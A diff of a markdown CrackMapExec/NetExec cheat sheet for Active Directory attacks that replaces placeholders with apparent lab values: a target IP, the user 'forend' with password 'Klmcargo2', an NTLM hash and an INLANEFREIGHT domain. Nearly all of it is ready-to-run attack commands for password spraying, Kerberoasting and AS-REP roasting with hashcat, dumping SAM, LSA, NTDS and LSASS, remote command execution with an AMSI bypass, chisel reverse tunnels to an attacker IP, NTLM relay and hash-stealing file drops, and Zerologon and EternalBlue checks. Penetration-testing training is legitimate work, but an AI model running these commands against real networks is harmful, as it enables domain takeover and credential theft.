@@ -5,7 +5,7 @@
 >
 > **FLOW:** INITIAL ENUM → DOMAIN DISCOVERY → CREDENTIAL ACQUISITION → AUTHENTICATED ENUM → PRIVILEGE ASSESSMENT → LATERAL MOVEMENT → DOMAIN IMPACT → DATA & CLEANUP
 >
-> **PRIMARY CHECKS:** `cme smb <target>` → `--gen-relay-list` → `--no-bruteforce` → `--asreproast` → `cmedb`
+> **PRIMARY CHECKS:** `cme smb 172.16.5.25` → `--gen-relay-list` → `--no-bruteforce` → `--asreproast` → `cmedb`
 >
 > **GOAL:** Map every host, validate every credential, dump every secret, and exploit every misconfiguration at scale using the exact syntax and flags documented in official CME methodologies. **Nothing is omitted.**
 
@@ -29,13 +29,13 @@ Provide a 100% comprehensive, exhaustively detailed reference for CrackMapExec. 
 ### Commands
 ```bash
 # Basic Host Discovery (OS version, SMB version, IP, Signing status)
-cme smb <target>
+cme smb 172.16.5.25
 
 # Generate Relay List (Maps network, saves ONLY hosts that don't require SMB signing)
-cme smb <target> --gen-relay-list output.txt
+cme smb 172.16.5.25 --gen-relay-list output.txt
 
 # Testing anonymous logon / Null sessions
-cme smb <target> -u 'nop' -p ''
+cme smb 172.16.5.25 -u 'nop' -p ''
 ```
 
 > [!CHECK] **Decision Branch:**
@@ -57,15 +57,15 @@ cme smb <target> -u 'nop' -p ''
 ### Commands
 ```bash
 # Enumerate computers on the target domain (Identify DCs)
-cme smb <target> -u <u> -p <p> --computers 
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --computers 
 # (If null session worked in Phase 1):
-cme smb <target> -u '' -p '' --computers
+cme smb 172.16.5.25 -u '' -p '' --computers
 
 # Get domain SID
-cme ldap <target> -u <u> -p <p> --get-sid
+cme ldap 172.16.5.25 -u forend -p Klmcargo2 --get-sid
 
 # Get DNS and IP information
-cme ldap <target> -u <u> -p <p> -M get-network -o ALL=true
+cme ldap 172.16.5.25 -u forend -p Klmcargo2 -M get-network -o ALL=true
 ```
 
 > [!CHECK] **Decision Branch:**
@@ -86,19 +86,19 @@ cme ldap <target> -u <u> -p <p> -M get-network -o ALL=true
 ### Commands
 ```bash
 # Safe Password Spraying (Tests one password per user line-by-line)
-cme smb <target> -u <u_file> -p <p_file> --no-bruteforce
+cme smb 172.16.5.25 -u <u_file> -p <p_file> --no-bruteforce
 
 # Continue spraying even if a valid credential is found
-cme smb <target> -u <u> -p <p> --continue-on-success
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --continue-on-success
 
 # Retrieve Kerberos 5 AS-REP etype 23 hash (Requires user list, can sometimes be done with null/low priv)
-cme ldap <target_fqdn> -u <u> -p <p> --asreproast asreproast.out
+cme ldap ACADEMY-EA-DC01.INLANEFREIGHT.LOCAL -u forend -p Klmcargo2 --asreproast asreproast.out
 
 # CRACKING COMMANDS (Hashcat)
 hashcat -m 18200 asreproast.out /usr/share/wordlists/rockyou.txt --force
 
 # Retrieves plaintext passwords pushed through Group Policy Preferences (GPP)
-cme smb <target> -u <u> -p <p> -M gpp_password
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M gpp_password
 ```
 
 > [!CHECK] **Decision Branch:**
@@ -119,41 +119,41 @@ cme smb <target> -u <u> -p <p> -M gpp_password
 ### Commands
 ```bash
 # --- SMB ENUMERATION ---
-cme smb <target> -u <u> -p <p> --sessions             # Enumerate active sessions
-cme smb <target> -u <u> -p <p> --shares               # Enumerate permissions on all shares
-cme smb <target> -u <u> -p <p> --disks                # Enumerate disks on the target
-cme smb <target> -u <u> -p <p> --loggedon-users       # Enumerate logged users on the target
-cme smb <target> -u <u> -p <p> --users                # Enumerate domain users on the target
-cme smb <target> -u <u> -p <p> --rid-brute [MAX_RID]  # Enumerate users by bruteforcing RID (Default: 4000)
-cme smb <target> -u <u> -p <p> --groups               # Enumerate domain groups
-cme smb <target> -u <u> -p <p> --local-group          # Enumerate local groups
-cme smb <target> -u <u> -p <p> --pass-pol             # Enumerate Password policy of the domain
-cme smb <target> -u <u> -p <p> --wmi "<QUERY>"        # Issue specified WMI query
-cme smb <target> -u <u> -p <p> --wmi-namespace "<NS>" # WMI Namespace (default: root\cimv2)
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --sessions             # Enumerate active sessions
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --shares               # Enumerate permissions on all shares
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --disks                # Enumerate disks on the target
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --loggedon-users       # Enumerate logged users on the target
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --users                # Enumerate domain users on the target
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --rid-brute [MAX_RID]  # Enumerate users by bruteforcing RID (Default: 4000)
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --groups               # Enumerate domain groups
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --local-group          # Enumerate local groups
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --pass-pol             # Enumerate Password policy of the domain
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --wmi "<QUERY>"        # Issue specified WMI query
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --wmi-namespace "<NS>" # WMI Namespace (default: root\cimv2)
 
 # --- LDAP ENUMERATION ---
-cme ldap <target> -u <u> -p <p> --users                   # Enumerate enabled domain users
-cme ldap <target> -u <u> -p <p> --groups                  # Enumerate domain groups
-cme ldap <target> -u <u> -p <p> --password-not-required   # Get list of users with flag PASSWD_NOTREQD
-cme ldap <target> -u <u> -p <p> --trusted-for-delegation  # Get users/computers with flag TRUSTED_FOR_DELEGATION
-cme ldap <target> -u <u> -p <p> --admin-count             # Get objects that had the value adminCount=1
+cme ldap 172.16.5.25 -u forend -p Klmcargo2 --users                   # Enumerate enabled domain users
+cme ldap 172.16.5.25 -u forend -p Klmcargo2 --groups                  # Enumerate domain groups
+cme ldap 172.16.5.25 -u forend -p Klmcargo2 --password-not-required   # Get list of users with flag PASSWD_NOTREQD
+cme ldap 172.16.5.25 -u forend -p Klmcargo2 --trusted-for-delegation  # Get users/computers with flag TRUSTED_FOR_DELEGATION
+cme ldap 172.16.5.25 -u forend -p Klmcargo2 --admin-count             # Get objects that had the value adminCount=1
 
 nxc ldap  support.htb -u '' -p ''  --query   "(sAMAccountName=samaccnt)" "" #deeper info about users
 
 # --- RDP ENUMERATION ---
-cme rdp <target> -u <u> -p <p> --nla-screenshot           # If NLA is disabled, screenshot the login prompt
-cme rdp <target> -u <u> -p <p> --screenshot               # Screenshot RDP if connection success
-cme rdp <target> -u <u> -p <p> --screentime <SECONDS>     # Time to wait for desktop image
-cme rdp <target> -u <u> -p <p> --res "WIDTHxHEIGHT"       # Resolution (Default: "1024x768")
+cme rdp 172.16.5.25 -u forend -p Klmcargo2 --nla-screenshot           # If NLA is disabled, screenshot the login prompt
+cme rdp 172.16.5.25 -u forend -p Klmcargo2 --screenshot               # Screenshot RDP if connection success
+cme rdp 172.16.5.25 -u forend -p Klmcargo2 --screentime <SECONDS>     # Time to wait for desktop image
+cme rdp 172.16.5.25 -u forend -p Klmcargo2 --res "WIDTHxHEIGHT"       # Resolution (Default: "1024x768")
 
 # --- FILE OPERATIONS & SHARE HUNTING ---
-cme smb <target> -u <u> -p <p> --spider <share_name> --pattern  "txt"       # Search for pattern
-cme smb <target> -u <u> -p <p> --spider <share_name> --regex "pass|cred"    # Search using regex
-cme smb <target> -u <u> -p <p> --spider <share_name> --content              # Enable content search
-cme smb <target> -u <u> -p <p> --share <share_name> --get-file <remote> <local> # Get files
-cme smb <target> -u <u> -p <p> --share <share_name> --put-file <local> <remote> # Put files
-cme smb <target> -u <u> -p <p> -M spider_plus -o EXCLUDE_DIR=IPC$,print$,NETLOGON,SYSVOL # Spider Plus
-cme smb <target> -u <u> -p <p> -M spider_plus -o READ_ONLY=false            # DANGER: Download all files
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --spider <share_name> --pattern  "txt"       # Search for pattern
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --spider <share_name> --regex "pass|cred"    # Search using regex
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --spider <share_name> --content              # Enable content search
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --share <share_name> --get-file <remote> <local> # Get files
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --share <share_name> --put-file <local> <remote> # Put files
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M spider_plus -o EXCLUDE_DIR=IPC$,print$,NETLOGON,SYSVOL # Spider Plus
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M spider_plus -o READ_ONLY=false            # DANGER: Download all files
 ```
 
 > [!CHECK] **Decision Branch:**
@@ -174,22 +174,22 @@ cme smb <target> -u <u> -p <p> -M spider_plus -o READ_ONLY=false            # DA
 ### Commands
 ```bash
 # Look for the magenta (Pwn3d!) indicator in standard SMB auth output
-cme smb <target> -u <u> -p <p>
+cme smb 172.16.5.25 -u forend -p Klmcargo2
 
 # Retrieve all computers an account has access to read (LAPS passwords)
-cme ldap <target> -u <u> -p <p> -M laps
+cme ldap 172.16.5.25 -u forend -p Klmcargo2 -M laps
 
 # Enumerate GMSA passwords
-cme ldap <target> -u <u> -p <p> --gmsa
+cme ldap 172.16.5.25 -u forend -p Klmcargo2 --gmsa
 
 # Read all ACEs of the target account
-cme ldap <target> -u <u> -p <p> -M daclread -o TARGET=<username> ACTION=read
+cme ldap 172.16.5.25 -u forend -p Klmcargo2 -M daclread -o TARGET=forend ACTION=read
 
 # Read all objects with DCSync privileges
-cme ldap <target> -u <u> -p <p> -M daclread -o TARGET_DN=<DN> ACTION=read RIGHTS=DCSync
+cme ldap 172.16.5.25 -u forend -p Klmcargo2 -M daclread -o TARGET_DN=<DN> ACTION=read RIGHTS=DCSync
 
 # Get the machine account quota for a user
-cme ldap <target> -u <u> -p <p> -M maq
+cme ldap 172.16.5.25 -u forend -p Klmcargo2 -M maq
 ```
 
 > [!CHECK] **Decision Branch:**
@@ -211,33 +211,33 @@ cme ldap <target> -u <u> -p <p> -M maq
 ### Commands
 ```bash
 # --- REMOTE COMMAND EXECUTION ---
-cme smb <target> -u <u> -p <p> -x <command>                 # Execute CMD (SMB)
-cme smb <target> -u <u> -p <p> -X <command>                 # Execute Powershell (SMB)
-cme winrm <target> -u <u> -p <p> -x <command>               # Execute CMD (WinRM)
-cme winrm <target> -u <u> -p <p> -X <command>               # Execute Powershell (WinRM)
-cme ssh <target> -u <u> -p <p> -x <command>                 # Execute via SSH (Password)
-cme ssh <target> -u <u> -p <p> --key-file <KEY_FILE> -x <command> # Execute via SSH (Key)
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -x <command>                 # Execute CMD (SMB)
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -X <command>                 # Execute Powershell (SMB)
+cme winrm 172.16.5.25 -u forend -p Klmcargo2 -x <command>               # Execute CMD (WinRM)
+cme winrm 172.16.5.25 -u forend -p Klmcargo2 -X <command>               # Execute Powershell (WinRM)
+cme ssh 172.16.5.25 -u forend -p Klmcargo2 -x <command>                 # Execute via SSH (Password)
+cme ssh 172.16.5.25 -u forend -p Klmcargo2 --key-file <KEY_FILE> -x <command> # Execute via SSH (Key)
 
 # Change Execution Method (Default: wmiexec. Options: smbexec, atexec)
-cme smb <target> -u <u> -p <p> -x <command> --exec-method <EXEC_METHOD>
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -x <command> --exec-method <EXEC_METHOD>
 
 # AMSI Bypass (Provide file with custom AMSI bypass script)
-cme smb <target> -u <u> -p <p> -X <command> --amsi-bypass <FILE>
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -X <command> --amsi-bypass <FILE>
 
 # --- PIVOTING (PROXYCHAINS & CHISEL) ---
 # Method 1: Attack Host as Chisel Server
 chisel server --reverse
-cme smb <target> -u <u> -p <p> -x "C:\Windows\Temp\chisel.exe client <ATTACKER_IP>:8080 R:socks"
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -x "C:\Windows\Temp\chisel.exe client 172.16.5.200:8080 R:socks"
 
 # Method 2: Target Machine as Chisel Server
-cme smb <target> -u <u> -p <p> -x "C:\Windows\Temp\chisel.exe server --socks5"
-chisel client <TARGET_IP>:8080 socks
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -x "C:\Windows\Temp\chisel.exe server --socks5"
+chisel client 172.16.5.25:8080 socks
 
 # --- KEEPASS & RDP MANAGEMENT ---
-cme smb <target> -u <u> -p <p> -M keepass_discover                                 # Locate KeePass config
-cme smb <target> -u <u> -p <p> -M keepass_trigger -o ACTION=ALL KEEPASS_CONFIG_PATH=<PATH> # KeePass chain attack
-cme smb <target> -u <u> -p <p> -M rdp -o ACTION=enable                             # Enable RDP
-cme smb <target> -u <u> -p <p> -M rdp -o ACTION=disable                            # Disable RDP
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M keepass_discover                                 # Locate KeePass config
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M keepass_trigger -o ACTION=ALL KEEPASS_CONFIG_PATH=<PATH> # KeePass chain attack
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M rdp -o ACTION=enable                             # Enable RDP
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M rdp -o ACTION=disable                            # Disable RDP
 ```
 
 > [!CHECK] **Decision Branch:**
@@ -260,34 +260,34 @@ cme smb <target> -u <u> -p <p> -M rdp -o ACTION=disable                         
 ### Commands
 ```bash
 # --- EXTRACTING SECRETS ---
-cme smb <target> -u <u> -p <p> --sam                # Dump Local SAM
-cme smb <target> -u <u> -p <p> --lsa                # Dump Local LSA
-cme smb <target> -u <u> -p <p> --ntds               # Dump NTDS.dit (drsuapi)
-cme smb <target> -u <u> -p <p> --ntds vss           # Dump NTDS.dit (VSS)
-cme smb <target> -u <u> -p <p> -M lsassy            # Dump LSASS (lsassy)
-cme smb <target> -u <u> -p <p> -M procdump          # Dump LSASS (procdump)
-cme smb <target> -u <u> -p <p> -M handlekatz        # Dump LSASS (handlekatz)
-cme smb <target> -u <u> -p <p> -M nanodump          # Dump LSASS (nanodump)
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --sam                # Dump Local SAM
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --lsa                # Dump Local LSA
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --ntds               # Dump NTDS.dit (drsuapi)
+cme smb 172.16.5.25 -u forend -p Klmcargo2 --ntds vss           # Dump NTDS.dit (VSS)
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M lsassy            # Dump LSASS (lsassy)
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M procdump          # Dump LSASS (procdump)
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M handlekatz        # Dump LSASS (handlekatz)
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M nanodump          # Dump LSASS (nanodump)
 
 # --- STEALING HASHES & COERCION ---
-cme smb <target> -u <u> -p <p> -M slinky -o SERVER=<YOUR_IP> NAME=<LNK_filename> # Slinky LNK
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M slinky -o SERVER=172.16.5.200 NAME=<LNK_filename> # Slinky LNK
 sudo responder -I tun0                                                               # Attacker: Responder
-ntlmrelayx.py -t <target> -smb2support --no-http                                     # Attacker: Relay
-cme smb <target> -u <u> -p <p> -M drop-sc -o URL=\\\\<YOUR_IP>\\secret SHARE=<shared_folder> FILENAME=<filename> # Drop-SC
+ntlmrelayx.py -t 172.16.5.25 -smb2support --no-http                                     # Attacker: Relay
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M drop-sc -o URL=\\\\172.16.5.200\\secret SHARE=<shared_folder> FILENAME=<filename> # Drop-SC
 
 # --- KERBEROASTING & MSSQL ---
-cme ldap <target_fqdn> -u <u> -p <p> --kerberoasting kerberoasting.out             # Kerberoast
+cme ldap ACADEMY-EA-DC01.INLANEFREIGHT.LOCAL -u forend -p Klmcargo2 --kerberoasting kerberoasting.out             # Kerberoast
 hashcat -m 13100 kerberoasting.out /usr/share/wordlists/rockyou.txt --force        # Crack TGS
-cme mssql <target> -u <u> -p <p> -M mssql_priv -o ACTION=privesc                   # MSSQL Privesc
-cme mssql <target> -u <u> -p <p> -x "<command>"                                    # MSSQL xp_cmdshell
+cme mssql 172.16.5.25 -u forend -p Klmcargo2 -M mssql_priv -o ACTION=privesc                   # MSSQL Privesc
+cme mssql 172.16.5.25 -u forend -p Klmcargo2 -x "<command>"                                    # MSSQL xp_cmdshell
 
 # --- VULNERABILITY SCANNING ---
-cme smb <target> -M Zerologon                 # CVE-2020-1472
-cme smb <target> -M PetitPotam                # PetitPotam
-cme smb <target> -M ms17-010                  # EternalBlue
-cme smb <target> -u <u> -p <p> -M nopac       # CVE-2021-42278/42287
-cme smb <target> -u <u> -p <p> -M dfscoerce   # DFSCoerce
-cme smb <target> -u <u> -p <p> -M shadowcoerce# ShadowCoerce
+cme smb 172.16.5.25 -M Zerologon                 # CVE-2020-1472
+cme smb 172.16.5.25 -M PetitPotam                # PetitPotam
+cme smb 172.16.5.25 -M ms17-010                  # EternalBlue
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M nopac       # CVE-2021-42278/42287
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M dfscoerce   # DFSCoerce
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M shadowcoerce# ShadowCoerce
 ```
 
 > [!CHECK] **Decision Branch:**
@@ -329,13 +329,13 @@ ls -la ~/.cme/spider_plus/
 
 # --- CLEANUP ---
 # Clean Slinky LNK files
-cme smb <target> -u <u> -p <p> -M slinky -o SERVER=<YOUR_IP> NAME=<LNK_filename> CLEAN=YES
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M slinky -o SERVER=172.16.5.200 NAME=<LNK_filename> CLEAN=YES
 # Clean SearchConnector-ms files
-cme smb <target> -u <u> -p <p> -M drop-sc -o CLEANUP=True FILENAME=<filename>
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -M drop-sc -o CLEANUP=True FILENAME=<filename>
 # Rollback MSSQL privileges
-cme mssql <target> -u <u> -p <p> -M mssql_priv -o ACTION=rollback
+cme mssql 172.16.5.25 -u forend -p Klmcargo2 -M mssql_priv -o ACTION=rollback
 # Remove uploaded tools
-cme smb <target> -u <u> -p <p> -x "del C:\Windows\Temp\chisel.exe"
+cme smb 172.16.5.25 -u forend -p Klmcargo2 -x "del C:\Windows\Temp\chisel.exe"
 ```
 
 > [!WARNING] **Decision Branch:**
@@ -347,25 +347,25 @@ cme smb <target> -u <u> -p <p> -x "del C:\Windows\Temp\chisel.exe"
 
 | Goal               | Exact Command Syntax                                                        |
 | ------------------ | --------------------------------------------------------------------------- |
-| **Anonymous Auth** | `cme smb <target> -u 'nop' -p ''`                                           |
-| **Hash Auth**      | `cme smb <target> -u <user> -H <NTLM_HASH>`                                 |
-| **Kerberos Auth**  | `cme smb <FQDN> -u <user> --kerberos`                                       |
-| **Safe Spray**     | `cme smb <target> -u <users> -p <passs> --no-bruteforce`                    |
-| **Continue Spray** | `cme smb <target> -u <user> -p <pass> --continue-on-success`                |
-| **RID Brute**      | `cme smb <target> -u <user> -p <pass> --rid-brute 5000`                     |
-| **Spider Plus**    | `cme smb <target> -u <user> -p <pass> -M spider_plus -o READ_ONLY=false`    |
-| **CMD Exec**       | `cme smb <target> -u <user> -p <pass> -x "whoami"`                          |
-| **PS Exec**        | `cme smb <target> -u <user> -p <pass> -X "Get-Process"`                     |
-| **Exec Method**    | `cme smb <target> -u <user> -p <pass> -x "whoami" --exec-method smbexec`    |
-| **Dump NTDS**      | `cme smb <DC_IP> -u <user> -p <pass> --ntds vss`                            |
-| **Dump LSASS**     | `cme smb <target> -u <user> -p <pass> -M nanodump`                          |
-| **Kerberoast**     | `cme ldap <FQDN> -u <user> -p <pass> --kerberoasting out.txt`               |
-| **ASREPRoast**     | `cme ldap <FQDN> -u <user> -p <pass> --asreproast out.txt`                  |
+| **Anonymous Auth** | `cme smb 172.16.5.25 -u 'nop' -p ''`                                           |
+| **Hash Auth**      | `cme smb 172.16.5.25 -u forend -H 2b576acbe6bcfda7294d6bd18041b8fe`                                 |
+| **Kerberos Auth**  | `cme smb inlanefreight.local -u forend --kerberos`                                       |
+| **Safe Spray**     | `cme smb 172.16.5.25 -u <users> -p <passs> --no-bruteforce`                    |
+| **Continue Spray** | `cme smb 172.16.5.25 -u forend -p Klmcargo2 --continue-on-success`                |
+| **RID Brute**      | `cme smb 172.16.5.25 -u forend -p Klmcargo2 --rid-brute 5000`                     |
+| **Spider Plus**    | `cme smb 172.16.5.25 -u forend -p Klmcargo2 -M spider_plus -o READ_ONLY=false`    |
+| **CMD Exec**       | `cme smb 172.16.5.25 -u forend -p Klmcargo2 -x "whoami"`                          |
+| **PS Exec**        | `cme smb 172.16.5.25 -u forend -p Klmcargo2 -X "Get-Process"`                     |
+| **Exec Method**    | `cme smb 172.16.5.25 -u forend -p Klmcargo2 -x "whoami" --exec-method smbexec`    |
+| **Dump NTDS**      | `cme smb 172.16.5.5 -u forend -p Klmcargo2 --ntds vss`                            |
+| **Dump LSASS**     | `cme smb 172.16.5.25 -u forend -p Klmcargo2 -M nanodump`                          |
+| **Kerberoast**     | `cme ldap inlanefreight.local -u forend -p Klmcargo2 --kerberoasting out.txt`               |
+| **ASREPRoast**     | `cme ldap inlanefreight.local -u forend -p Klmcargo2 --asreproast out.txt`                  |
 | **Hashcat Kerb**   | `hashcat -m 13100 out.txt /usr/share/wordlists/rockyou.txt --force`         |
 | **Hashcat ASREP**  | `hashcat -m 18200 out.txt /usr/share/wordlists/rockyou.txt --force`         |
-| **MSSQL Privesc**  | `cme mssql <target> -u <user> -p <pass> -M mssql_priv -o ACTION=privesc`    |
-| **Export JSON**    | `cme smb <target> ... --export $(pwd)/out.txt && sed -i "s/'/\"/g" out.txt` |
-| **Clean Slinky**   | `cme smb <target> ... -M slinky -o SERVER=IP NAME=file.lnk CLEAN=YES`       |
+| **MSSQL Privesc**  | `cme mssql 172.16.5.25 -u forend -p Klmcargo2 -M mssql_priv -o ACTION=privesc`    |
+| **Export JSON**    | `cme smb 172.16.5.25 ... --export $(pwd)/out.txt && sed -i "s/'/\"/g" out.txt` |
+| **Clean Slinky**   | `cme smb 172.16.5.25 ... -M slinky -o SERVER=IP NAME=file.lnk CLEAN=YES`       |
 
 ---
 
@@ -402,23 +402,23 @@ Dumping all attributes for all users will generate a **massive** amount of termi
 **Pro-Tip:** Always pipe this to a file or grep it, otherwise it will flood your screen and you'll miss the actual goodies.
 ```bash
 # Save it to a file to read later
-nxc ldap <IP> -u <user> -p <pass> -M query -o QUERY="(objectClass=user)" ATTR=* > all_users_raw.txt
+nxc ldap 172.16.5.25 -u forend -p Klmcargo2 -M query -o QUERY="(objectClass=user)" ATTR=* > all_users_raw.txt
 
 # Or, grep specifically for the fields you actually care about (like info, description, or comments)
-nxc ldap <IP> -u <user> -p <pass> -M query -o QUERY="(objectClass=user)" ATTR=* | grep -iE "info|description|comment|password" -B 2 -A 2
+nxc ldap 172.16.5.25 -u forend -p Klmcargo2 -M query -o QUERY="(objectClass=user)" ATTR=* | grep -iE "info|description|comment|password" -B 2 -A 2
 ```
 
 >[!QUESTION] **The Native Linux Alternative (`ldapsearch`)**
 If you ever drop into a Linux shell on the box and don't have NetExec installed, `ldapsearch` does this natively. By default, if you don't specify which attributes you want at the end of the command, it returns **all** of them:
 
 ```bash
-ldapsearch -x -H ldap://<IP> -D '<domain>\<user>' -w '<pass>' -b "DC=<domain>,DC=<local>" "(objectClass=user)" > full_ldap_dump.txt
+ldapsearch -x -H ldap://172.16.5.25 -D 'inlanefreight.local\forend' -w 'Klmcargo2' -b "DC=inlanefreight.local,DC=<local>" "(objectClass=user)" > full_ldap_dump.txt
 ```
 
 > [!DONE] **Field Manual Update**
 Add this to your `Active Directory/Enumeration/LDAP` notes:
 
 **Raw LDAP Dumping:**
-- [ ] **NetExec (Specific Users/Attrs):** `nxc ldap <IP> -u <user> -p <pass> -M query -o QUERY="(sAMAccountName=targetuser)" ATTR=*`
-- [ ] **NetExec (All Users/All Attrs):** `nxc ldap <IP> -u <user> -p <pass> -M query -o QUERY="(objectClass=user)" ATTR=*`
+- [ ] **NetExec (Specific Users/Attrs):** `nxc ldap 172.16.5.25 -u forend -p Klmcargo2 -M query -o QUERY="(sAMAccountName=targetuser)" ATTR=*`
+- [ ] **NetExec (All Users/All Attrs):** `nxc ldap 172.16.5.25 -u forend -p Klmcargo2 -M query -o QUERY="(objectClass=user)" ATTR=*`
 - [ ] **Rule of Thumb:** Never just run a raw dump to the terminal. Always output to a file (`> dump.txt`) or grep for keywords (`info`, `desc`, `pass`, `admin`) to filter out the noise of standard AD metadata.
